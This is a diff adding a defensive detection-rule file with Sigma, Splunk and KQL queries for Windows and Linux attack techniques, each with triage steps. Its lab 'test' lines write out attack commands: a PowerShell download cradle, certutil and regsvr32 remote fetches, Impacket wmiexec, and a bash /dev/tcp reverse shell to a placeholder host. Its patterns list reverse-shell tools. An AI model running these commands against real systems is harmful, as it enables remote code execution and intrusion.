@@ -1,0 +1,459 @@
+# ~/detections rules. Format is in the build_ref.py docstring.
+# Initial access and execution.
+
+=== Office app spawns a shell or script host
+attack: T1566.001, T1204.002
+tactic: initial-access
+platform: windows
+source: Sysmon 1 or Security 4688 (with command-line auditing), Defender DeviceProcessEvents
+level: high
+why: A macro or document exploit almost always has to start something: cmd, PowerShell, a script host or a LOLBin. Word, Excel and Outlook have very few legitimate reasons to do that, so the parent/child pair alone is a strong signal.
+fp: Business macros and add-ins that really do shell out (finance workbooks, mail-merge tools). Allow-list them by exact command line or document path, never by parent alone.
+triage: Read the parent's command line: it usually holds the document path. Find where the file came from (email attachment, browser download, USB).
+triage: Decode the child's command line and note any URL, IP or dropped file.
+triage: Check the child for network connections and file writes in the next five minutes.
+triage: Search mail logs for the same sender, subject or attachment hash across other mailboxes.
+triage: If a payload ran, isolate the host and reset the user's sessions before anything else.
+test: In a lab VM with Office, add a macro that runs Shell "cmd.exe /c whoami" and open the document. Atomic Red Team T1204.002 has ready-made macro tests.
+--- sigma
+title: Office application spawns a shell or script host
+id: {id}
+status: experimental
+description: Word, Excel, PowerPoint, Outlook or Access starting a shell, script host or common LOLBin.
+logsource:
+    category: process_creation
+    product: windows
+detection:
+    selection_parent:
+        ParentImage|endswith:
+            - '\WINWORD.EXE'
+            - '\EXCEL.EXE'
+            - '\POWERPNT.EXE'
+            - '\OUTLOOK.EXE'
+            - '\MSACCESS.EXE'
+    selection_child:
+        Image|endswith:
+            - '\cmd.exe'
+            - '\powershell.exe'
+            - '\pwsh.exe'
+            - '\wscript.exe'
+            - '\cscript.exe'
+            - '\mshta.exe'
+            - '\rundll32.exe'
+            - '\regsvr32.exe'
+            - '\certutil.exe'
+    condition: selection_parent and selection_child
+falsepositives:
+    - Business macros that shell out on purpose (allow-list by command line)
+level: high
+tags:
+    - attack.initial-access
+    - attack.t1566.001
+    - attack.execution
+    - attack.t1204.002
+--- spl
+index=sysmon EventCode=1
+  (ParentImage="*\\WINWORD.EXE" OR ParentImage="*\\EXCEL.EXE" OR ParentImage="*\\POWERPNT.EXE"
+   OR ParentImage="*\\OUTLOOK.EXE" OR ParentImage="*\\MSACCESS.EXE")
+  (Image="*\\cmd.exe" OR Image="*\\powershell.exe" OR Image="*\\pwsh.exe" OR Image="*\\wscript.exe"
+   OR Image="*\\cscript.exe" OR Image="*\\mshta.exe" OR Image="*\\rundll32.exe"
+   OR Image="*\\regsvr32.exe" OR Image="*\\certutil.exe")
+| table _time host User ParentImage ParentCommandLine Image CommandLine
+--- kql
+DeviceProcessEvents
+| where InitiatingProcessFileName in~ ("winword.exe", "excel.exe", "powerpnt.exe", "outlook.exe", "msaccess.exe")
+| where FileName in~ ("cmd.exe", "powershell.exe", "pwsh.exe", "wscript.exe", "cscript.exe",
+                      "mshta.exe", "rundll32.exe", "regsvr32.exe", "certutil.exe")
+| project Timestamp, DeviceName, AccountName, InitiatingProcessFileName,
+          InitiatingProcessCommandLine, FileName, ProcessCommandLine
+
+=== Web server process spawns a shell (web shell)
+attack: T1505.003, T1190
+tactic: persistence
+platform: windows, linux
+source: Sysmon 1 or 4688 on IIS hosts, auditd or Sysmon for Linux on web hosts, Defender DeviceProcessEvents
+level: high
+why: A web shell turns an upload or injection bug into a remote command prompt. The web server worker (w3wp, httpd, nginx, php-fpm, Tomcat's java) then becomes the parent of whoami, cmd or sh, which it should almost never be.
+fp: Health-check scripts, CGI apps and some admin panels legitimately call a shell. Baseline the exact command lines per server first.
+triage: List every child the web process started in the last 24 hours; attackers usually run whoami, ipconfig or id first.
+triage: Pull web access logs for the same minute and look for the POST that triggered it (unusual .aspx, .jsp or .php path, odd user agent).
+triage: Look for newly created script files in the web root (Sysmon 11, DeviceFileEvents) and hash them.
+triage: Check whether the app pool identity touched credentials or moved laterally.
+test: In a DVWA or WebGoat lab, use the command-injection or file-upload lesson to run id or whoami through the web app.
+--- sigma
+title: Web server process spawns a shell
+id: {id}
+status: experimental
+description: IIS, Apache, nginx, PHP or Tomcat worker starting a command shell or recon command.
+logsource:
+    category: process_creation
+    product: windows
+detection:
+    selection_parent:
+        ParentImage|endswith:
+            - '\w3wp.exe'
+            - '\httpd.exe'
+            - '\nginx.exe'
+            - '\php-cgi.exe'
+            - '\tomcat.exe'
+            - '\tomcat9.exe'
+    selection_child:
+        Image|endswith:
+            - '\cmd.exe'
+            - '\powershell.exe'
+            - '\pwsh.exe'
+            - '\whoami.exe'
+            - '\net.exe'
+            - '\ipconfig.exe'
+            - '\certutil.exe'
+    condition: selection_parent and selection_child
+falsepositives:
+    - Web apps that shell out by design (baseline per server)
+level: high
+tags:
+    - attack.persistence
+    - attack.t1505.003
+--- spl
+index=sysmon EventCode=1
+  (ParentImage="*\\w3wp.exe" OR ParentImage="*\\httpd.exe" OR ParentImage="*\\nginx.exe"
+   OR ParentImage="*\\php-cgi.exe" OR ParentImage="*\\tomcat*.exe")
+  (Image="*\\cmd.exe" OR Image="*\\powershell.exe" OR Image="*\\pwsh.exe" OR Image="*\\whoami.exe"
+   OR Image="*\\net.exe" OR Image="*\\ipconfig.exe" OR Image="*\\certutil.exe")
+| stats count values(CommandLine) as commands by host ParentImage
+--- kql
+// Windows and Linux in one query (Defender covers both)
+DeviceProcessEvents
+| where InitiatingProcessFileName in~ ("w3wp.exe", "httpd.exe", "nginx.exe", "php-cgi.exe",
+                                       "apache2", "httpd", "nginx", "php-fpm", "java")
+| where FileName in~ ("cmd.exe", "powershell.exe", "pwsh.exe", "whoami.exe", "net.exe",
+                      "sh", "bash", "dash", "whoami", "id", "uname", "curl", "wget")
+| project Timestamp, DeviceName, InitiatingProcessFileName, FileName, ProcessCommandLine
+
+=== Encoded PowerShell command line
+attack: T1059.001, T1027
+tactic: execution
+platform: windows
+source: Sysmon 1 or 4688, Defender DeviceProcessEvents. PowerShell script block logging (4104) shows the decoded text.
+level: medium
+why: -EncodedCommand takes Base64 of UTF-16LE text, which hides the real command from a quick glance at the logs. PowerShell accepts any unique prefix of the flag (-e, -en, -enc, -EncodedCommand) plus the alias -ec, so the rule matches the pattern, not one spelling.
+fp: SCCM, Intune and some RMM agents push encoded commands. Allow-list by parent process and the decoded content, not the encoded blob.
+triage: Decode it: [Text.Encoding]::Unicode.GetString([Convert]::FromBase64String($b)), or CyberChef "From Base64" then "Decode text (UTF-16LE)".
+triage: Look for a second layer (IEX, another Base64 blob, gzip via IO.Compression).
+triage: Check the parent: Office, a browser, wscript or a service is far worse than an admin's terminal.
+triage: Pull 4104 events from the same host and minute for the full script.
+test: powershell -enc dwBoAG8AYQBtAGkAOwAgAGgAbwBzAHQAbgBhAG0AZQA= (that is "whoami; hostname" as UTF-16LE Base64). Note the rule needs 20+ Base64 characters, so a tiny payload like plain "whoami" slips under it: decide if that gap matters to you.
+--- sigma
+title: Encoded PowerShell command line
+id: {id}
+status: experimental
+description: PowerShell started with -EncodedCommand or any of its short forms, followed by a Base64 blob.
+logsource:
+    category: process_creation
+    product: windows
+detection:
+    selection_img:
+        Image|endswith:
+            - '\powershell.exe'
+            - '\pwsh.exe'
+    selection_cli:
+        CommandLine|re: '(?i)\s[-/]e[a-z]*\s+[A-Za-z0-9+/=]{20,}'
+    condition: selection_img and selection_cli
+falsepositives:
+    - Management agents (SCCM, Intune, RMM tools)
+level: medium
+tags:
+    - attack.execution
+    - attack.t1059.001
+    - attack.defense-evasion
+    - attack.t1027
+--- spl
+index=sysmon EventCode=1 (Image="*\\powershell.exe" OR Image="*\\pwsh.exe")
+| regex CommandLine="(?i)\s[-/]e[a-z]*\s+[A-Za-z0-9+/=]{20,}"
+| rex field=CommandLine "(?i)\s[-/]e[a-z]*\s+(?<b64>[A-Za-z0-9+/=]{20,})"
+| table _time host User ParentImage CommandLine b64
+--- kql
+DeviceProcessEvents
+| where FileName in~ ("powershell.exe", "pwsh.exe")
+| where ProcessCommandLine matches regex @"(?i)\s[-/]e[a-z]*\s+[A-Za-z0-9+/=]{20,}"
+| extend b64 = extract(@"(?i)\s[-/]e[a-z]*\s+([A-Za-z0-9+/=]{20,})", 1, ProcessCommandLine)
+| extend decoded = base64_decode_tostring(b64)   // shows UTF-16 with gaps between letters; still readable
+| project Timestamp, DeviceName, AccountName, InitiatingProcessFileName, ProcessCommandLine, decoded
+
+=== PowerShell download cradle
+attack: T1059.001, T1105
+tactic: execution
+platform: windows
+source: Sysmon 1 or 4688, Defender DeviceProcessEvents. 4104 script block logging catches cradles that are built at runtime.
+level: high
+why: "Download and run in memory" is the classic first stage: IEX (New-Object Net.WebClient).DownloadString(url). Nothing touches disk, so file-based AV can miss it, but the command line gives it away.
+fp: Installers for developer tools (Chocolatey, some vendor bootstrap scripts) use exactly this pattern. Allow-list the URL, not the technique.
+triage: Pull the URL and check its reputation, age of the domain and whether other hosts fetched it (proxy logs).
+triage: Check what the process did next: child processes, network connections, injected threads.
+triage: If 4104 is on, read the script block for the second stage.
+test: In a lab, host a harmless script with python3 -m http.server and run IEX (iwr http://LAB-IP:8000/hello.ps1 -UseBasicParsing).
+--- sigma
+title: PowerShell download cradle
+id: {id}
+status: experimental
+description: PowerShell command line that downloads content and executes it.
+logsource:
+    category: process_creation
+    product: windows
+detection:
+    selection_img:
+        Image|endswith:
+            - '\powershell.exe'
+            - '\pwsh.exe'
+    selection_exec:
+        CommandLine|contains:
+            - 'IEX'
+            - 'Invoke-Expression'
+            - '| iex'
+    selection_dl:
+        CommandLine|contains:
+            - 'DownloadString'
+            - 'DownloadFile'
+            - 'DownloadData'
+            - 'Net.WebClient'
+            - 'Invoke-WebRequest'
+            - 'iwr '
+            - 'Invoke-RestMethod'
+            - 'irm '
+            - 'Start-BitsTransfer'
+    condition: selection_img and selection_exec and selection_dl
+falsepositives:
+    - Package-manager bootstrap scripts (allow-list by URL)
+level: high
+tags:
+    - attack.execution
+    - attack.t1059.001
+    - attack.command-and-control
+    - attack.t1105
+--- spl
+index=sysmon EventCode=1 (Image="*\\powershell.exe" OR Image="*\\pwsh.exe")
+  (CommandLine="*IEX*" OR CommandLine="*Invoke-Expression*")
+  (CommandLine="*DownloadString*" OR CommandLine="*DownloadFile*" OR CommandLine="*Net.WebClient*"
+   OR CommandLine="*Invoke-WebRequest*" OR CommandLine="*iwr *" OR CommandLine="*Invoke-RestMethod*"
+   OR CommandLine="*irm *" OR CommandLine="*Start-BitsTransfer*")
+| rex field=CommandLine "(?<url>https?://[^\s'\")]+)"
+| table _time host User ParentImage url CommandLine
+--- kql
+DeviceProcessEvents
+| where FileName in~ ("powershell.exe", "pwsh.exe")
+| where ProcessCommandLine has_any ("IEX", "Invoke-Expression")
+| where ProcessCommandLine has_any ("DownloadString", "DownloadFile", "DownloadData", "Net.WebClient",
+          "Invoke-WebRequest", "iwr", "Invoke-RestMethod", "irm", "Start-BitsTransfer")
+| extend url = extract(@"(https?://[^\s'"")]+)", 1, ProcessCommandLine)
+| project Timestamp, DeviceName, AccountName, InitiatingProcessFileName, url, ProcessCommandLine
+
+=== certutil used to download or decode files
+attack: T1105, T1140
+tactic: execution
+platform: windows
+source: Sysmon 1 or 4688, Defender DeviceProcessEvents
+level: high
+why: certutil.exe is a signed Windows binary that can fetch a URL (-urlcache -f) and decode Base64 (-decode). Attackers use it so they do not have to bring their own downloader. Admins almost never use either flag.
+fp: Rare. Some PKI troubleshooting uses -urlcache to view the cache (without a URL). Check the command line.
+triage: Get the URL and the output file path from the command line; hash the file and check it.
+triage: Look at what ran the file next (Sysmon 1 with that path as Image).
+triage: Check proxy logs for the same URL from other hosts.
+test: certutil -urlcache -f http://LAB-IP:8000/test.txt C:\Users\Public\test.txt
+--- sigma
+title: certutil used to download or decode files
+id: {id}
+status: experimental
+description: certutil with -urlcache, -verifyctl or -decode, a common living-off-the-land download.
+logsource:
+    category: process_creation
+    product: windows
+detection:
+    selection_img:
+        - Image|endswith: '\certutil.exe'
+        - OriginalFileName: 'CertUtil.exe'
+    selection_cli:
+        CommandLine|contains|windash:
+            - '-urlcache'
+            - '-verifyctl'
+            - '-decode'
+            - '-decodehex'
+    condition: selection_img and selection_cli
+falsepositives:
+    - PKI troubleshooting (rare, check for a URL)
+level: high
+tags:
+    - attack.command-and-control
+    - attack.t1105
+    - attack.defense-evasion
+    - attack.t1140
+--- spl
+index=sysmon EventCode=1 (Image="*\\certutil.exe" OR OriginalFileName="CertUtil.exe")
+  (CommandLine="*urlcache*" OR CommandLine="*verifyctl*" OR CommandLine="*decode*")
+| table _time host User ParentImage CommandLine
+--- kql
+DeviceProcessEvents
+| where FileName =~ "certutil.exe" or ProcessVersionInfoOriginalFileName =~ "CertUtil.exe"
+| where ProcessCommandLine has_any ("urlcache", "verifyctl", "decode", "decodehex")
+| project Timestamp, DeviceName, AccountName, InitiatingProcessFileName, ProcessCommandLine
+
+=== mshta, rundll32 or regsvr32 running remote or script content
+attack: T1218.005, T1218.010, T1218.011
+tactic: execution
+platform: windows
+source: Sysmon 1 or 4688, Defender DeviceProcessEvents
+level: high
+why: These are signed Windows binaries that can run script or code for you: mshta runs HTA or inline VBScript/JScript, rundll32 can run JavaScript through mshtml, and regsvr32 /i:URL scrobj.dll ("Squiblydoo") runs a remote scriptlet. A URL or a script protocol on their command line is rarely legitimate.
+fp: Old intranet HTA apps (mshta with a local path, not a URL). Some installers call rundll32 with url.dll,OpenURL for a help link.
+triage: Pull the URL or inline script from the command line and fetch it in a sandbox, never on the host.
+triage: Check the parent (an email client, browser or Office app means user-delivered).
+triage: Look for network connections from the LOLBin itself; mshta and regsvr32 talking to the internet is the tell.
+test: mshta vbscript:Execute("CreateObject(""WScript.Shell"").Run ""calc"":close") in a lab VM, or regsvr32 /s /n /u /i:http://LAB-IP:8000/test.sct scrobj.dll with a harmless scriptlet.
+--- sigma
+title: LOLBin runs remote or inline script content
+id: {id}
+status: experimental
+description: mshta, rundll32 or regsvr32 with a URL, a script protocol or scrobj.dll on the command line.
+logsource:
+    category: process_creation
+    product: windows
+detection:
+    selection_mshta:
+        Image|endswith: '\mshta.exe'
+        CommandLine|contains:
+            - 'http://'
+            - 'https://'
+            - 'javascript:'
+            - 'vbscript:'
+    selection_rundll:
+        Image|endswith: '\rundll32.exe'
+        CommandLine|contains:
+            - 'javascript:'
+            - 'mshtml,RunHTMLApplication'
+            - 'http://'
+            - 'https://'
+    selection_regsvr:
+        Image|endswith: '\regsvr32.exe'
+        CommandLine|contains:
+            - 'scrobj.dll'
+            - '/i:http'
+            - '-i:http'
+    condition: 1 of selection_*
+falsepositives:
+    - Legacy intranet HTA tools, installer help links (url.dll,OpenURL)
+level: high
+tags:
+    - attack.defense-evasion
+    - attack.t1218.005
+    - attack.t1218.010
+    - attack.t1218.011
+--- spl
+index=sysmon EventCode=1
+  ((Image="*\\mshta.exe" (CommandLine="*http*" OR CommandLine="*javascript:*" OR CommandLine="*vbscript:*"))
+   OR (Image="*\\rundll32.exe" (CommandLine="*javascript:*" OR CommandLine="*RunHTMLApplication*" OR CommandLine="*http*"))
+   OR (Image="*\\regsvr32.exe" (CommandLine="*scrobj.dll*" OR CommandLine="*/i:http*" OR CommandLine="*-i:http*")))
+| table _time host User ParentImage Image CommandLine
+--- kql
+DeviceProcessEvents
+| where (FileName =~ "mshta.exe" and ProcessCommandLine has_any ("http://", "https://", "javascript:", "vbscript:"))
+     or (FileName =~ "rundll32.exe" and ProcessCommandLine has_any ("javascript:", "RunHTMLApplication", "http://", "https://"))
+     or (FileName =~ "regsvr32.exe" and ProcessCommandLine has_any ("scrobj.dll", "/i:http", "-i:http"))
+| project Timestamp, DeviceName, AccountName, InitiatingProcessFileName, FileName, ProcessCommandLine
+
+=== WMI or Impacket remote execution
+attack: T1047, T1021.002
+tactic: execution
+platform: windows
+source: Sysmon 1 or 4688 on the target host, Defender DeviceProcessEvents
+level: high
+why: Remote WMI (wmic /node, Invoke-WmiMethod, Impacket's wmiexec) makes the target's WmiPrvSE.exe start the command. wmiexec also redirects output to a file on ADMIN$ named like __1700000000.123, which is a very specific artifact to key on.
+fp: SCCM and some monitoring tools run commands through WMI. They do not write output to \\127.0.0.1\ADMIN$\__ files.
+triage: Find the source: 4624 logon type 3 on the target a second before, with the source IP and account.
+triage: Check what the commands were (whoami, net group, reg save are typical).
+triage: Treat the source account as compromised until proven otherwise.
+test: From one lab VM: impacket-wmiexec LAB/user:pass@TARGET whoami, or wmic /node:TARGET process call create "cmd /c whoami".
+--- sigma
+title: WMI provider host spawns a shell
+id: {id}
+status: experimental
+description: WmiPrvSE.exe starting cmd or PowerShell, plus the Impacket wmiexec output-file pattern.
+logsource:
+    category: process_creation
+    product: windows
+detection:
+    selection_wmi:
+        ParentImage|endswith: '\WmiPrvSE.exe'
+        Image|endswith:
+            - '\cmd.exe'
+            - '\powershell.exe'
+            - '\pwsh.exe'
+    selection_impacket:
+        CommandLine|contains: '\\127.0.0.1\ADMIN$\__'
+    condition: 1 of selection_*
+falsepositives:
+    - SCCM or monitoring jobs that use WMI (baseline their command lines)
+level: high
+tags:
+    - attack.execution
+    - attack.t1047
+    - attack.lateral-movement
+    - attack.t1021.002
+--- spl
+index=sysmon EventCode=1
+  ((ParentImage="*\\WmiPrvSE.exe" (Image="*\\cmd.exe" OR Image="*\\powershell.exe" OR Image="*\\pwsh.exe"))
+   OR CommandLine="*\\\\127.0.0.1\\ADMIN$\\__*")
+| table _time host User ParentImage Image CommandLine
+--- kql
+DeviceProcessEvents
+| where (InitiatingProcessFileName =~ "wmiprvse.exe" and FileName in~ ("cmd.exe", "powershell.exe", "pwsh.exe"))
+     or ProcessCommandLine has @"\\127.0.0.1\ADMIN$\__"
+| project Timestamp, DeviceName, AccountName, FileName, ProcessCommandLine
+
+=== Linux reverse shell one-liner
+attack: T1059.004
+tactic: execution
+platform: linux
+source: auditd execve records, Sysmon for Linux event 1, Defender for Endpoint on Linux (DeviceProcessEvents)
+level: high
+why: Almost every Linux foothold ends in a reverse shell, and the common ones are short, well known one-liners: bash -i >& /dev/tcp/IP/PORT, nc -e, a mkfifo pipe, or a Python or socat socket. Real admin work rarely looks like that.
+fp: CTF practice and red-team exercises on purpose. Some debugging uses socat or nc, but not with -e or exec:.
+triage: Grab the destination IP and port from the command line and block it at the egress firewall.
+triage: Find the parent: a web server or database process means remote code execution, a user's shell means a stolen login.
+triage: Check for persistence the attacker added next (cron, systemd units, authorized_keys).
+test: On a lab box: start nc -lvnp 4444 on another VM, then run bash -c 'bash -i >& /dev/tcp/LAB-IP/4444 0>&1'.
+--- sigma
+title: Linux reverse shell one-liner
+id: {id}
+status: experimental
+description: Command lines that match common reverse-shell patterns.
+logsource:
+    category: process_creation
+    product: linux
+detection:
+    selection:
+        CommandLine|contains:
+            - '/dev/tcp/'
+            - '/dev/udp/'
+            - 'nc -e'
+            - 'ncat -e'
+            - 'nc -c'
+            - 'mkfifo /tmp/'
+            - 'socat exec:'
+            - 'socat tcp-connect'
+            - 'pty.spawn('
+            - 'socket.socket('
+    condition: selection
+falsepositives:
+    - Authorized red-team or CTF practice
+level: high
+tags:
+    - attack.execution
+    - attack.t1059.004
+--- spl
+index=linux (sourcetype=linux:audit type=EXECVE) OR (sourcetype=sysmon:linux EventCode=1)
+  ("/dev/tcp/" OR "/dev/udp/" OR "nc -e" OR "ncat -e" OR "nc -c" OR "mkfifo /tmp/"
+   OR "socat exec:" OR "socat tcp-connect" OR "pty.spawn(" OR "socket.socket(")
+| table _time host user CommandLine _raw
+--- kql
+DeviceProcessEvents
+| where ProcessCommandLine has_any ("/dev/tcp/", "/dev/udp/", "nc -e", "ncat -e", "nc -c", "mkfifo /tmp/",
+                                    "socat exec:", "socat tcp-connect", "pty.spawn(", "socket.socket(")
+| project Timestamp, DeviceName, AccountName, InitiatingProcessFileName, ProcessCommandLine
